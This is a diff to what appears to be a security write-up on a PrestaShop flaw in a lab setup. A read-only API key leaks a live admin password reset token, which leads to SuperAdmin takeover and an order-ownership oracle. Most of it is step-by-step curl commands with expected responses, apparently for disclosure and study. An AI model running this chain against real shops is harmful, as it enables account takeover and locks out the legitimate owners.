@@ -203,17 +203,20 @@ Three things are already done, right here, from one `GET`. The bcrypt hash is di
 **Step 2. Trigger the reset yourself.** No API key here, no session, just the public form. It needs a CSRF token, so fetch the login page first and reuse its token and cookie jar.
 
 ```bash
-curl -c jar -s "$SHOP/$ADMIN/" -o login.html
+curl -c jar -s "$SHOP/$ADMIN/login" -o login.html
 TOKEN=$(grep -o 'name="request_password_reset\[_token\]" value="[^"]*"' login.html | cut -d'"' -f4)
 
 curl -b jar -c jar -s -o /dev/null -w '%{http_code}\n' \
   -X POST "$SHOP/$ADMIN/request-password-reset" \
-  -d "request_password_reset[email_forgot]=admin@lab.local" \
-  -d "request_password_reset[_token]=$TOKEN" \
-  -d "request_password_reset[buttons][submit_login]="
+  --data-urlencode "request_password_reset[email_forgot]=admin@lab.local" \
+  --data-urlencode "request_password_reset[_token]=$TOKEN" \
+  --data-urlencode "request_password_reset[buttons][submit_login]="
 ```
 
-Expected: `200`. The shop now has a live token sitting in the database, and it has helpfully mailed that token to the real administrator. The attacker never needs that email, though, which is the whole point of the next step.
+Expected: `302`. The shop now has a live token sitting in the database, and it has helpfully mailed that token to the real administrator. The attacker never needs that email, though, which is the whole point of the next step.
+
+![reset request accepted, HTTP 302](/assets/img/prestashop_ro_api_key/04-reset-trigger.png)
+*Triggering the reset through the public form, no key and no session — HTTP 302, and the token is now live in the database.*
 
 **Step 3. Read the live token through the read-only key.**
 
@@ -230,8 +233,11 @@ Expected:
 
 And there it is. This is the whole flaw in a single response. A `GET` only key just read a credential that authorises a password write on another principal. The field that was empty in step 1 now holds a live token I can use.
 
-![live reset token read through a read-only key](/assets/img/prestashop_ro_api_key/04-reset-token-read.png)
-*Before and after. Left: the token field empty. Right: the same field holding the live 40 character token, read back through the read-only key.*
+![reset_password_token empty before any reset](/assets/img/prestashop_ro_api_key/04-token-empty.png)
+*Before: `GET /api/employees/1` through the read-only key, the token field empty.*
+
+![live reset token read through a read-only key](/assets/img/prestashop_ro_api_key/04-token-read.png)
+*After the request: the same field now holds the live 40 character token, read straight back through the read-only key.*
 
 **Step 4. The reset form answers an anonymous requester.**
 
@@ -241,6 +247,9 @@ curl -s -o /dev/null -w '%{http_code} %{size_download}\n' \
 ```
 
 Expected: `200 13863`. That's a password form, served with no session at all.
+
+![reset-password URL built from the leaked token](/assets/img/prestashop_ro_api_key/05-reset-url.png)
+*The reset-password URL assembled from the token read through the API key.*
 
 ![reset form served anonymously](/assets/img/prestashop_ro_api_key/05-reset-form.png)
 *The reset password form in a private window, token in the address bar, no login wall in front of it.*
@@ -267,7 +276,10 @@ grep -c -E 'Dashboard|Catalog|Customers|Modules|Advanced Parameters' bo.html
 
 Expected: `200` on the reset, then `200 158471` on the login, then `5` menu entries matched. That session is SuperAdmin.
 
-![back office dashboard](/assets/img/prestashop_ro_api_key/06-backoffice.png)
+![password changed successfully](/assets/img/prestashop_ro_api_key/06-reset-success.png)
+*The reset form confirms the password was changed, still with no authentication involved.*
+
+![back office dashboard](/assets/img/prestashop_ro_api_key/06-dashboard.png)
 *The back office dashboard, logged in with the attacker-chosen password. Full left menu, including Modules and Advanced Parameters.*
 
 From a SuperAdmin session, installing a module is a supported path to code execution on the host, so this doesn't stop at the admin panel. And the legitimate owner is now locked out of the account whose password just got rewritten.
@@ -430,6 +442,9 @@ done
 ```
 
 Expected: `application/pdf` for order 8, `text/html` for 1 to 7. That differential tells you exactly which orders belong to the key holder, which is a neat little oracle on top of everything else.
+
+![enumeration oracle across order ids](/assets/img/prestashop_ro_api_key/09-oracle.png)
+*Replaying one key across order ids: `application/pdf` only for the order the key owns, `text/html` for the rest.*
 
 **Step 5. Write a password onto a guest account.**
 
